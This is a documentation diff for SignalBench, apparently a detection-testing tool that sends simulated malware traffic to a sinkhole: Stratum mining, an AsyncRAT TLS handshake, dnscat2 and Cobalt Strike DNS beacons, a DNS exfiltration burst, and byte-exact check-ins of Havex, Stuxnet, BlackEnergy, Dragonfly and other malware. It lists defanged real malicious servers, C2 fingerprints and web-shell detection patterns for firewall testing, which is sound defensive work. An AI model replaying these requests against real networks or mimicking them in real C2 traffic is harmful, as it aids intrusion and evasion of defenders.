-   - Client sends mining.submit with the current job_id and an incrementing nonce
-   - Server responds with accepted result and a new mining.notify (sb02, sb03, sb04, sb05)
-   - Client updates job_id from the notify; if no notify is received, synthesises the next expected job_id
-4. Client sends mining.ping; server responds with mining.pong
-5. A top-up sleep is applied if total elapsed time is under 5 seconds
-
-Phase 2 uses direct TCP connections implemented in Rust; no shell commands are invoked. Both refused and timed-out connections still generate telemetry because a TCP SYN is sent regardless of outcome.
-
-Phase 3: AsyncRAT TLS Handshake
-
-After Phase 2 completes, the technique opens a TLS connection to the sinkhole on port 8888. The sinkhole presents a pre-generated self-signed certificate with CN=AsyncRAT Server. The TLS handshake is sufficient to trigger the AsyncRAT Snort rule, which fires on the server certificate CN during SSL negotiation inspection.
-
-Commands executed (Phase 3):
-```bash
-openssl s_client -connect <sinkhole_ip>:8888 -brief -servername asyncrat.signalbench.local </dev/null
-```
-
-Phase 4: Raw DNS Probes
-
-After Phase 3, two sets of raw UDP packets are sent directly to the sinkhole IP on port 53 using a Tokio UDP socket. No shell commands are invoked and no response is expected; the outbound UDP packet is the telemetry event.
-
-1. dnscat2 tunnel-init packet (78 bytes): Transaction ID `00 01`, flags `01 00` (standard query, RD=1), one question with a label containing `!command` at byte 18 of the QNAME. Targets the snort3-malware-cnc.rules MALWARE-CNC dnscat2 DNS tunnelling channel initialisation rule.
-
-2. Cobalt Strike DNS beacons (27 bytes each): QNAME label `\x03aaa\x05stage\x00`. Sent twice: QTYPE 0x0001 (A record, sid:45906) then QTYPE 0x0010 (TXT record, sid:45907). Targets snort3-malware-cnc.rules MALWARE-CNC CobaltStrike DNS Beacon outbound rules.
-
-3. T1048-style high-volume DNS exfiltration burst: 120 dig queries sent in batches at 10 QPS directly to the sinkhole IP under the t1048.signalbench.sigre.xyz authoritative zone. Each query encodes a 14-character base32-hex chunk label, collectively encoding approximately 16 KB of synthetic payload over roughly 12 seconds. The burst generates high-frequency DNS traffic volume that complements the low-frequency malformed-packet probes above and exercises volume-threshold detection rules that the three-packet raw UDP probes do not reach.
 
 Parameters:
-- `log_file`: Path to save connection log (default: /tmp/signalbench_suspicious_domains.log)
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_http.log)
 - `timeout`: Connection timeout in seconds (default: 3)
 
 Artefacts:
-- Connection attempt log at the configured log_file path (cleaned up automatically)
-- /tmp/.signalbench_t1071_hosts_modified (root mode only; removed on cleanup)
+- Connection log at the configured log_file path (removed at cleanup)
+- The /etc/hosts marker block (root only, when this run added it; removed at cleanup, and on an error)
+
+Cleanup:
+- As root, removes the marker block from /etc/hosts, if this run added it, in one rename. With one of the two markers missing it changes nothing, and the cleanup fails naming the lines to remove by hand
+- Removes the log
 
 Detection opportunities:
-- DNS queries to suspicious TLDs (.tk, .ru, .cn, .xyz, .top, .pw, .cc)
-- Connections to known malicious infrastructure patterns
-- High-entropy domain name patterns (DGA detection)
-- Beaconing behaviour patterns
-- PoshC2: `Cookie: SessionID=` header with binary POST body (snort3-malware-cnc.rules)
-- Sliver: IE11 User-Agent (`Trident/7.0; rv:11.0`) with `?_=<hex>` URI suffix (snort3-malware-other.rules)
-- Cobalt Strike HTTP: auth_token cookie pattern, /oscp/ URI, binary /submit.php?id= POST, /mPlayer URI, /compatible?id= check-in sequence, /track JSON body with cli and l- keys (snort3-malware-cnc.rules sids 63772/65446/300048/54175/54182/56616)
-- Mythic: `JhY3Rpb24iOi` base64 URI parameter; decoded value contains UUID dashes at fixed offsets and a JSON open brace (snort3-malware-cnc.rules)
-- Havoc: jquery-masquerade GET with `Server: Apache` in the request; DEADBEEF and B16B00B5 magic bytes at offset 4 of POST body (snort3-malware-cnc.rules)
-- BabyShark: /momyshark route with Chrome/70 User-Agent (indicator-based; no dedicated Snort rule)
-- Mining pool connection patterns (pool.*, stratum.*)
-- Stratum JSON-RPC exchange over TCP 3333/4444 (mining.subscribe, mining.authorize, mining.submit, mining.ping); classified by Palo Alto App-ID as stratum-mining
-- Tor proxy patterns (.onion.link)
-- AsyncRAT TLS: server certificate CN=AsyncRAT Server on TLS handshake (snort3-malware-cnc.rules; flow:to_client,established; service:ssl)
-- dnscat2 DNS: raw UDP/53 with `!command` bytes at QNAME offset 18 (snort3-malware-cnc.rules)
-- Cobalt Strike DNS: QTYPE A and TXT beacons with aaa.stage QNAME label (snort3-malware-cnc.rules sids 45906/45907)
-- High-volume DNS burst: >100 DNS queries to the same authoritative zone within ~12 seconds (T1048-style volume threshold); sourced from a single process with dig in the command line
-- Connections to TEST-NET IP ranges
-- CDN/API masquerading domain patterns
+- DNS queries to suspicious TLDs (.tk, .ru, .cn, .xyz, .top, .pw, .cc) and DGA-like names
+- Connections to port 4444 with C2 HTTP fingerprints: PoshC2 `SessionID=` cookie on a POST to /news.php; Sliver `PHPSESSID` cookie with the Trident/7.0 "like Gecko" User-Agent and a `?_=` URI; Cobalt Strike `auth_token` cookie, /oscp/, binary /submit.php?id= POST, /mPlayer, /compatible?id=, /track JSON; Havoc DEADBEEF/B16B00B5 binary POST bodies and the jquery GET with a `Server: Apache` request header; AdaptixC2 `X-Beacon-Id` header; Empire RoutingPacket `session` cookie; Mythic `JhY3Rpb24iOi` base64 URI parameter
+- Web shell request patterns (`shell.php?cmd=`, `z0`/`z1`/`z2` parameters, `update.aspx` with `clazz=SolarWinds.Orion`, `/cgi-bin/php.cgi` with `../../../etc/passwd`)
+- BabyShark `/momyshark?key=` with a pipe-delimited User-Agent; dnscat2 over HTTP as `Go-http-client/1.1` binary POSTs with `X-Session-ID`
+- Root mode: an /etc/hosts rewrite mapping many unrelated domains to one address
+
+### T1071-IOC-STRATUM - Suspicious Domain Connections - Stratum Mining Protocol Simulation
+
+Description:  
+Simulates Stratum v1 cryptocurrency mining sessions to trigger mining-pool network detections. Connects to pool.signalbench-mining.com and stratum.signalbench-crypto.net on ports 3333 and 4444 (four sessions) and runs the full Stratum JSON-RPC exchange on each for at least 5 seconds, long enough for a firewall that identifies applications to classify the traffic (Palo Alto App-ID: `stratum-mining`).
+
+How it works:
+1. Resolves the sinkhole IP as T1071-IOC-HTTP does; as root, adds the same /etc/hosts marker block (shared with T1071-IOC-HTTP, and left as it is if present)
+2. For each mining host, checks with `getent hosts` whether it resolves to the sinkhole IP: if it does, connects by name; if not, connects to the sinkhole IP directly (nothing is skipped). The TCP connect is bounded to 3 seconds
+3. On each connection (newline-framed JSON-RPC; each write bounded to 2 seconds, each read to about 2 seconds):
+   1. Sends `mining.subscribe` (`signalbench/<version>`, e.g. `signalbench/1.11.1`); reads the subscribe result, `mining.set_difficulty` and `mining.notify`, taking the job id from the notify (`sb00` if none)
+   2. Sends `mining.authorize` (`signalbench.worker1` / `x`); reads the result, difficulty and notify; answers `client.get_version` with `signalbench/<version>` if the server asked for it
+   3. Sends four `mining.submit` rounds 1 second apart (worker, job id, extranonce2 `00000000`, ntime `00000001`, random nonce), taking each next job id from the server's notify or, if none came, `sb02` to `sb05`
+   4. Sends `mining.ping` and reads the reply
+   5. Sleeps until 5 seconds have passed since the connect
+4. Logs refused and timed-out connections as such; no shell command is run. The run is `FAILED` when none connected
+
+Parameters:
+- `log_file`: Path to save session log (default: /tmp/signalbench_t1071_stratum.log)
+
+Artefacts:
+- Session log at the configured log_file path (removed at cleanup)
+- The /etc/hosts marker block (root only, when this run added it; removed at cleanup as T1071-IOC-HTTP does)
+
+Detection opportunities:
+- Outbound TCP connections to ports 3333 or 4444 carrying Stratum JSON-RPC (mining.subscribe, mining.authorize, mining.submit, mining.ping)
+- Palo Alto App-ID classification as stratum-mining after the 5-second dwell
+- Lookups of mining-pool-like names (pool.*, stratum.*)
+
+### T1071-IOC-ASYNCRAT - Suspicious Domain Connections - AsyncRAT TLS Certificate Simulation
+
+Description:  
+Initiates a TLS 1.2 handshake to the sinkhole's port 8888 with `openssl s_client`. The sinkhole presents a self-signed certificate with CN=AsyncRAT Server. TLS 1.2 is required: in TLS 1.3 the Certificate message is encrypted, making the CN= IOC invisible to inline inspection without full TLS decryption; `-tls1_2` keeps the Certificate in plaintext on the wire. SNI is set to asyncrat.signalbench.local.
+
+How it works:
+1. Resolves the sinkhole IP from `sinkhole.signalbench.sigre.xyz` (fallback `198.135.184.22`); /etc/hosts is not touched
+2. Runs the handshake, bounded to the timeout plus 2 seconds, and logs the certificate line openssl prints. The result is `PARTIAL` when it was not completed (refused, filtered, too slow) and `UNAVAILABLE`, with nothing sent, when openssl is not installed
+
+Commands executed:
+```bash
+openssl s_client -connect <sinkhole_ip>:8888 -tls1_2 -brief -servername asyncrat.signalbench.local </dev/null
+```
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_asyncrat.log)
+- `timeout`: Connection timeout in seconds (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Outbound TLS connections to the non-standard port 8888
+- A TLS 1.2 handshake whose server certificate carries CN=AsyncRAT Server (visible to inline inspection without SSL decryption)
+
+### T1071-IOC-DNS - Suspicious Domain Connections - Malware DNS Probe Simulation
+
+Description:  
+Sends raw UDP/53 DNS probes to the sinkhole IP from one UDP socket: a dnscat2 tunnel-initialisation packet, two Cobalt Strike DNS beacons, and a T1048-style high-volume exfiltration burst. No reply is read; the outbound packets are the telemetry.
+
+How it works:
+1. Resolves the sinkhole IP from `sinkhole.signalbench.sigre.xyz` (fallback `198.135.184.22`); /etc/hosts is not touched and no shell command is run
+2. dnscat2 tunnel init (78 bytes): transaction ID `00 01`, RD set, one question whose first label is 60 bytes (`0x3C`) beginning `dcat2!command` (`!command` at bytes 18-25 of the packet) and padded with `A`, QTYPE A. Targets the snort3-malware-cnc.rules MALWARE-CNC dnscat2 DNS tunneling channel initialization rule
+3. Cobalt Strike DNS beacons (27 bytes each): QNAME `aaa.stage`, sent as QTYPE A (sid 45906), then TXT (sid 45907)
+4. High-volume burst: 120 queries at 10 per second (about 12 seconds), alternating A and TXT, each for `<l1>.<l2>.<l3>.t1048.signalbench.sigre.xyz` with three 60-character URL-safe-base64 labels of 45 random bytes each: 135 bytes a query, 16,200 bytes in all, clearing the >15 KB single-domain exfiltration threshold
+
+Parameters:
+- `log_file`: Path to save probe log (default: /tmp/signalbench_t1071_dns.log)
+
+Artefacts:
+- Probe log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Raw UDP/53 packets matching the dnscat2 tunnel-init signature (78 bytes, 0x3C label length, `dcat2!command`)
+- Cobalt Strike DNS A/TXT beacons with the QNAME aaa.stage (sids 45906/45907)
+- High-volume DNS: 120 queries in about 12 seconds with URL-safe-base64 labels under one zone (T1048 exfiltration threshold >15 KB)
+
+## COMMAND AND CONTROL - Malware Check-ins
+
+Nine techniques, one for each threat, each with every method known for it, because one firewall names this method and another that one. Each sends HTTP requests in the shapes that malware uses to report to its control server, to the sinkhole's port 80, or [to another SignalBench host](#from-one-signalbench-host-to-another). First come 19 requests: the 18 check-ins with a name of the project's own in the Host header, and Volt Typhoon's again with the address it goes to there; then, in eight of the nine, the same ones once more with the [servers the malware itself used](#the-published-names), 19 requests. `signalbench suite ot-malware-check-ins` runs all nine; `signalbench suite c2-framework-profiling` runs none of them.
+
+This is ordinary HTTP, as the malware uses it from office computers or, for VPNFilter, routers. It is not a controller protocol, and nothing here reaches or imitates a PLC: for that, see the [ATT&CK for ICS techniques](#attck-for-ics). No malware is involved, and no real data is sent.
+
+How each of them works:
+1. Resolves the sinkhole IP from `sinkhole.signalbench.sigre.xyz`, with no fallback address: when the name does not resolve, or a DNS security policy answers it with `198.135.184.22` (a third party's sinkhole, the fallback of the older T1071-IOC-* techniques) or with this host itself (`0.0.0.0`, `127.0.0.1`), nothing is sent and the run is `FAILED`. No name in a Host header, neither the technique's own under `t1071.signalbench.sigre.xyz` nor a published one, is looked up, and /etc/hosts is not touched: every connection goes to the sinkhole's address
+2. Sends each request byte for byte on a socket, on its own connection, one second apart, with no shell command, curl or HTTP library. The bytes are the same in every run
+3. Reads each answer until the sinkhole closes, the timeout, or 64 KiB. To three of the requests the sinkhole answers with a page rules look for: Havex's, Karagany's and Kapeka's. The others get a small neutral page, but for Volt Typhoon's second, with the address in the Host header: that one gets the sinkhole's default page, nginx's welcome page
+4. Sends the check request, and if the sinkhole's own page answers it, the versions with the published names, in the same way
+5. Logs each connection's source address and port (to find it in a firewall's log), the request, and the answer's status line
+
+A check-in counts as answered only when its whole answer came back. An answer that breaks off after its status line is not counted, and is named as cut off: a firewall that blocks on the sinkhole's answer lets its first segment through. None answered is `FAILED`, some is `PARTIAL`, and each one not answered is named with the reason; a reset, or silence, is what a blocking firewall looks like. The run goes on after a check-in that was blocked. An answer other than HTTP 200 is named (a firewall's block page looks like that). Whether Havex's, Karagany's or Kapeka's page arrived is said apart from that, and so is each other check-in answered with a page that is not the one the sinkhole has for it: a sinkhole older than these techniques answers so, which is no failure to send, and so does a firewall or proxy with a page of its own, and then the check-in may not have reached the sinkhole. `--dry-run` lists the check-ins and sends nothing, not even a DNS lookup.
+
+#### The published names
+
+A firewall that judges the name a client asks for (its URL category, a list of bad domains and addresses) finds nothing in a name of the project's. So eight of the nine techniques send their check-ins once more with the servers the malware itself had, as the reports about it name them, in the Host header; the rest of each request is the same, byte for byte. Volt Typhoon is the ninth: the report on its User-Agent names no server. Innocent sites that were broken into and used, as most of Havex's servers were, are left out.
+
+- A published name is text in that one header. The connection goes to the sinkhole's address like all the others. The name is never looked up, never connected to, and never a fallback
+- Something on the path that forwards by the Host header instead of the address, as some proxies do, would take such a request to the real server. So a check request goes before the first one: `GET /` with `Host: signalbench.invalid`, a name that cannot exist (RFC 6761), on which such a proxy normally fails. The sinkhole answers it with a page of its own that no other server gives. Only when that page comes back whole, in an HTTP 200, are the published names sent. Otherwise none is, and the result says so and why. That is not a failure: the result is then what the technique's own check-ins came to. A sinkhole older than this answers the check request with another page, so with one the published names are never sent
+- The check request has a limit. A proxy that forwards by the Host header but takes a name that does not exist to the address after all passes the check, and would then take a published name to the real server. SignalBench itself connects only to the sinkhole's address, and cannot see where something on the path takes a request from there; the project has tried this with stand-ins and knows of no product that does it. So each answer to a published name is looked at too. One that is not the sinkhole's may be the real server's: the result says so, and the rest of that technique's published names are not sent (the run is then `PARTIAL`). A reset, silence and the HTTP 403 or 503 of a block page do not end them, so a firewall that blocks in one of these ways still sees every name; one that answers with a page of its own in an HTTP 200, or with a redirect, sees only the first of each technique
+- The two are counted apart: `6 of 6 answered; with published names 6 of 6`. Once the published names are sent they count like the others: when one of all the requests is not answered the run is `PARTIAL`, and the text names it, with the published name if it had one
+- Here, in the console, in the log and in a dry run the names are written so that nothing turns them into a link: `www.example[.]com`, `192.0.2[.]1`. In the request itself they are whole
+
+What a firewall may add to the alerts of each technique: its URL category for the name or address, and Palo Alto threat 14984 (Suspicious HTTP Evasion Found, Informational), for a request whose Host header names an address that is not the one connected to. The threats are those seen with the reference script, which sent the same 19 requests across a Palo Alto firewall on 2026-12-24, and the categories those the same firewall gave SignalBench's own requests on 2026-12-25:
+
+| Published server | Technique | URL category | Palo Alto threat |
+|------------------|-----------|--------------|------------------|
+| `www.jklgdf789dh43[.]com` | T1071-IOC-HAVEX | malware | 13488 |
+| `www.mypremierfutbol[.]com` | T1071-IOC-STUXNET | malware | 13051 |
+| `www.todaysfutbol[.]com` | T1071-IOC-STUXNET | malware | 13051 |
+| `46.165.222[.]28` | T1071-IOC-BLACKENERGY | medium-risk | 14984 |
+| `95.143.193[.]131` | T1071-IOC-BLACKENERGY | malware | 14984 |
+| `psamtek[.]cn` | T1071-IOC-BLACKENERGY | command-and-control | 12653 |
+| `93.190.137[.]212` | T1071-IOC-TELEBOTS | streaming-media | 14984 |
+| `95.141.37[.]3` | T1071-IOC-TELEBOTS | insufficient-content | 14984 |
+| `80.233.134[.]147` | T1071-IOC-TELEBOTS | computer-and-internet-info | 14984 |
+| `93.171.216[.]118` | T1071-IOC-DRAGONFLY | medium-risk | 14984 |
+| `176.53.11[.]130` | T1071-IOC-DRAGONFLY | insufficient-content | 14984 |
+| `184.154.150[.]66` | T1071-IOC-DRAGONFLY | malware | 30520, 14984 |
+| `103.6.146[.]194` | T1071-IOC-VPNFILTER | medium-risk | 14984 |
+| `toknowall[.]com` | T1071-IOC-VPNFILTER | malware | none |
+| `88.80.148[.]65` | T1071-IOC-KAPEKA | malware | 14984 |
+| `findupdatems[.]com` | T1071-IOC-HADES | parked | none |
+
+The firewall stopped none of the 19. 13488 (Havex), 13051 (Stuxnet, for either name) and 12653 (BlackEnergy, the bot's request) are the Critical threats it also raised when the same requests had the server's own address in the Host header. 14984 came for each of the thirteen requests with an address, four of them with BlackEnergy's `46.165.222[.]28`, and for none of the six with a name. Eight of the sixteen servers are sorted as malware or command-and-control, so a policy on URL categories can act on Havex, Stuxnet, BlackEnergy, Dragonfly, VPNFilter and Kapeka even where no threat is raised, as with `toknowall[.]com`. SignalBench sends these requests a second or two apart, and 14984 then came once for each technique with an address, not for each request. That is what one firewall said: another may sort these servers otherwise, and so may the same one later.
+
+#### From one SignalBench host to another
+
+`signalbench voltron run --server <server> -t T1071-IOC-STUXNET -a <attacker> -v <victim>`
+
+Under Voltron each goes from the attacker to the sinkhole, as standalone, unless a victim is named. With one, the same requests go to the victim: the same bytes, in the same order, a second apart, the project's names and the published ones in the Host header alike.
+
+- The victim's device serves the attacker alone, on TCP 80, or on 10080 when it may not bind that (run its client as root). It answers these names and paths as the sinkhole does, byte for byte, its own address with the sinkhole's default page for Volt Typhoon's request, and any name it does not know as the check request: its page for `/`, a 404 for anything else. It looks no name up, passes nothing on and runs nothing
+- Each request has a connection of its own, and nothing is sent on one before the device has said over the control channel that it accepted that very connection, addresses and ports. A connection that ends anywhere else, at what a port forward leads to or at a proxy that makes its own to the victim, is closed without a byte, and the rest are not opened
+- A proxy that keeps both ends' addresses and ports is not seen by that. So the check request goes before the published names here too, and must bring back the device's page; the limit of that check is the one given above
+- FLOW PROVEN (or FLOW PROVEN ON FALLBACK PORT, on 10080) when the device saw every connection and every request was answered with the device's own page. Otherwise NOT PROVEN, and the reason names the requests that were not: a firewall that stops one of them shows here
+- The log has the same as for the sinkhole, and `--dry-run` without Voltron describes the run against the sinkhole. `timeout` is at most 6 here, so that the longest of them ends before the device does (180 s)
+- The server and both clients must be 1.11.1 or later. The server refuses the run when one of the clients is older, and names it; nothing is sent
+
+The rules named below:
+- Emerging Threats (Suricata): written from HOME_NET to EXTERNAL_NET (and back, for an answer), so they fire only when the sinkhole is outside HOME_NET; a lab sinkhole on a private address usually is not
+- Palo Alto Networks: a threat is named only where one was seen. On 2026-12-24 the project's reference script sent the same 18 requests, with the server's own address in the Host header, across a Palo Alto firewall, which raised four Critical threats: 13488 (Havex), 13051 (Stuxnet), 12653 (BlackEnergy) and 86758 (Volt Typhoon). It raised no malware alert on the other 14; for one of them, Dragonfly's credential lure, it raised 30520 (HTTP OPTIONS Method, Informational). The first three came again for the same requests with [the published names](#the-published-names). 86758 came again on 2026-12-25, when SignalBench sent its request with a name there instead of the address in the Host header; it is sent both ways, as another firewall may name only one of them. That day SignalBench's own check-ins went across the same firewall, and it raised for each technique the alerts named here
+
+An endpoint sensor sees SignalBench's own process open the connections to port 80, and no child process.
+
+### T1071-IOC-HAVEX - Suspicious Domain Connections - Havex Check-in
+
+Description:  
+The check-in of Havex ([S0093](https://attack.mitre.org/software/S0093/)), the Windows remote access trojan the Dragonfly group used against energy companies, reported in 2014.
+
+The request, with the Host header `havex.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| Havex check-in | GET `/index.php?id=012345678901234567890123456789OTLABX-01-234-567890123`, nothing after the id | 2020083; the answer: 2018243, 2018244 | `www.jklgdf789dh43[.]com` |
+
+The server is from Kaspersky, Crouching Yeti, 2014.
+
+The sinkhole answers with Havex's reply page (`<mega http-equiv=` ... `</head><body>`, and the comment `<!--havexhavex-->`), and the result says whether it came back.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_havex.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Palo Alto Networks: threat 13488, `Havex.Gen Command And Control Traffic` (Critical), as seen on 2026-12-24 with the reference script, with the published name in the Host header too ([the published names](#the-published-names))
+- Emerging Threats rules 2020083 (the check-in), 2018243 and 2018244 (the reply page)
+- An Internet Explorer 7 User-Agent from a Linux host, in a request with no Accept header
+
+### T1071-IOC-STUXNET - Suspicious Domain Connections - Stuxnet Check-in
+
+Description:  
+The check-in of Stuxnet ([S0603](https://attack.mitre.org/software/S0603/)), the worm found in 2010 that changed the programs of Siemens controllers. The request is what its Windows part sent to its control servers.
+
+The request, with the Host header `stuxnet.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| Stuxnet check-in | GET `/index.php?data=66a96e28` and 32 more hexadecimal digits | 2011300 | `www.mypremierfutbol[.]com`, `www.todaysfutbol[.]com` |
+
+The servers are from Symantec, W32.Stuxnet Dossier.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_stuxnet.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Palo Alto Networks: threat 13051, `Stuxnet.Gen Command and Control Traffic` (Critical), as seen on 2026-12-24 with the reference script, with either published name in the Host header too ([the published names](#the-published-names))
+- Emerging Threats rule 2011300
+- An Internet Explorer 7 User-Agent from a Linux host, in a request with no Accept header
+
+### T1071-IOC-BLACKENERGY - Suspicious Domain Connections - BlackEnergy Check-ins
+
+Description:  
+Six check-ins of BlackEnergy ([S0089](https://attack.mitre.org/software/S0089/)), the Windows malware found at the Ukrainian electricity distributors after the outages of December 2015.
+
+The six requests, in the order they are sent, with the Host header `blackenergy.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| BlackEnergy check-in | POST `/getcfg.php`, form body `id=OTLAB_TEST&bid=otlab01&t=1` | 2019283 | `46.165.222[.]28` |
+| BlackEnergy 2 encrypted | POST `/getcfg.php`, form body `otlab=` and 64 hexadecimal digits | 2010885 | `46.165.222[.]28` |
+| BlackEnergy 2 plugin | POST `/getcfg.php`, form body `getp=otlab&id=xOTLAB_01234567&ln=en&bid=1&nt=2600&cn=otlab` | 2010886 | `46.165.222[.]28` |
+| BlackEnergy 2 check-in | POST `/otlab.php`, form body `id=OTLAB&bid=1&dv=1&dpv=1` | 2019281 | `46.165.222[.]28` |
+| BlackEnergy configuration | GET `/dirconf/check.php` | 2019412, which matches only a numeric Host: raised with the published address, not with our name | `95.143.193[.]131` |
+| BlackEnergy bot | POST `/otlab/stat.php`, form body `id=xOTLAB_01234567&build_id=1`, `Cache-Control: no-cache` | 2007668; also 2018078, written for another bot, Kbot | `psamtek[.]cn` |
+
+The servers are from Kaspersky, BE2 custom plugins, 2014 (the first four), ESET, Black Hat 2022 (the configuration's) and Arbor, BlackEnergy DDoS bot, 2007 (the bot's).
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_blackenergy.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Palo Alto Networks: threat 12653, `Bot: BlackEnergy Command and Control` (Critical), as seen on 2026-12-24 when the reference script sent the bot's request, with the published name in the Host header too ([the published names](#the-published-names))
+- Palo Alto Networks: threat 14984, `Suspicious HTTP Evasion Found` (Informational), for the other five requests with their published addresses, as seen on 2026-12-24 with the reference script
+- Emerging Threats rules 2019283, 2010885, 2010886, 2019281, 2019412 and 2007668, one for each request. 2019412, the configuration request's, matches only a numeric Host: it is raised by the one with the published address there, not by the one with SignalBench's own name. The bot's request also raises 2018078, written for another bot, Kbot: that is no mistake
+- An Internet Explorer 7 User-Agent from a Linux host, in requests with no Accept header
+
+### T1071-IOC-TELEBOTS - Suspicious Domain Connections - TeleBots Check-ins
+
+Description:  
+Three check-ins of the Windows tools of TeleBots, the BlackEnergy group's successors ([G0034](https://attack.mitre.org/groups/G0034/)), reported in 2016 at Ukrainian financial companies.
+
+The three requests, in the order they are sent, with the Host header `telebots.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| TeleBots check-in 1 | POST `/Hello` (a URI of six characters), form body `varname=otlab-test` | 2023654 | `93.190.137[.]212` |
+| TeleBots check-in 2 | POST `/` (a URI of one character), no Content-Type, body `value=otlab-test` | 2023652 | `95.141.37[.]3` |
+| TeleBots user agent | POST `/otlab`, User-Agent exactly `Mozilla/5.0;`, no Content-Type | 2023653 | `80.233.134[.]147` |
+
+The servers are from ESET, TeleBots, 2016.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_telebots.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Emerging Threats rules 2023654, 2023652 and 2023653, one for each request
+- Palo Alto Networks: threat 14984, `Suspicious HTTP Evasion Found` (Informational), for each request with its published address, as seen on 2026-12-24 with the reference script ([the published names](#the-published-names))
+- A User-Agent of exactly `Mozilla/5.0;`, an Internet Explorer 7 one from a Linux host, and requests with no Accept header
+
+### T1071-IOC-DRAGONFLY - Suspicious Domain Connections - Dragonfly Check-ins
+
+Description:  
+Three requests of the Dragonfly group ([G0035](https://attack.mitre.org/groups/G0035/)), which goes after energy companies: the check-ins of its malware Karagany ([S0094](https://attack.mitre.org/software/S0094/)) and Goodor, and its credential lure, a planted link to a picture that makes Windows ask the attacker's server for it and is after the user's password hash. The group's Havex is T1071-IOC-HAVEX.
+
+The three requests, in the order they are sent, with the Host header `dragonfly.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| Karagany check-in | POST `/check_value.php`, form body `identifiant=otlab&version=1` | 2018443; the answer: 2018629 | `93.171.216[.]118` |
+| Goodor check-in | GET `/otlab.aspx?abc=<32 hexadecimal digits>&def=otlab&ghi=<the same 32>`, User-Agent `Go-http-client/1.1` | 2024894 | `176.53.11[.]130` |
+| Dragonfly credential lure | OPTIONS `/ame_icon.png`, no User-Agent | 2024899 | `184.154.150[.]66` |
+
+The servers are from Talos, LightsOut, 2014 (Karagany's), One Night in Norfolk, 2020 (Goodor's) and CISA, March 2018 (the credential lure's).
+
+The sinkhole answers Karagany's check-in with an order to download and run a file, `work:1|downexec` and a URL whose name cannot exist (`ot-lab.invalid`). SignalBench does not follow it; the result says whether it came back.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_dragonfly.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Palo Alto Networks: threat 30520, `HTTP OPTIONS Method` (Informational), as seen on 2026-12-24 when the reference script sent the credential lure's request
+- Palo Alto Networks: for the published addresses threat 14984, `Suspicious HTTP Evasion Found` (Informational), and for the credential lure's the URL category `malware`, as seen on 2026-12-24 with the reference script ([the published names](#the-published-names))
+- Emerging Threats rules 2018443 (Karagany), 2018629 (the order in the answer), 2024894 (Goodor) and 2024899 (the credential lure)
+- An HTTP OPTIONS request for a picture, and an Internet Explorer 7 User-Agent from a Linux host
+
+### T1071-IOC-VPNFILTER - Suspicious Domain Connections - VPNFilter Check-in
+
+Description:  
+A request of VPNFilter ([S1010](https://attack.mitre.org/software/S1010/)), the malware of 2018 for small routers and network storage. One of its modules watched Modbus traffic.
+
+The request, with the Host header `vpnfilter.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| VPNFilter check-in | GET `/otlab`, `Accept: */*`, User-Agent exactly `curl53` | 2026429 | `103.6.146[.]194`, `toknowall[.]com` |
+
+The servers are from Talos, 2018; the name was seized by the FBI.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_vpnfilter.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Emerging Threats rule 2026429
+- Palo Alto Networks: the URL category `malware` for the published name, and threat 14984, `Suspicious HTTP Evasion Found` (Informational), for the published address, as seen on 2026-12-24 with the reference script ([the published names](#the-published-names))
+- A User-Agent of exactly `curl53`
+
+### T1071-IOC-VOLTTYPHOON - Suspicious Domain Connections - Volt Typhoon Check-ins
+
+Description:  
+A request with the User-Agent published for Volt Typhoon ([G1017](https://attack.mitre.org/groups/G1017/)), the group found in the networks of critical infrastructure in the United States, reported in 2023.
+
+The request goes twice, the same but for the Host header, because a firewall may name only one of the two:
+
+| Check-in | Request | Host header | Emerging Threats rule |
+|----------|---------|-------------|-----------------------|
+| Volt Typhoon user agent | GET `/otlab`, User-Agent `Mozilla/5.0 (Windows NT 6.1; WOW64; rv:68.0)`, three tabs, four spaces, `Gecko/20100101 Firefox/68.0` | `volttyphoon.t1071.signalbench.sigre.xyz` | 2048899 |
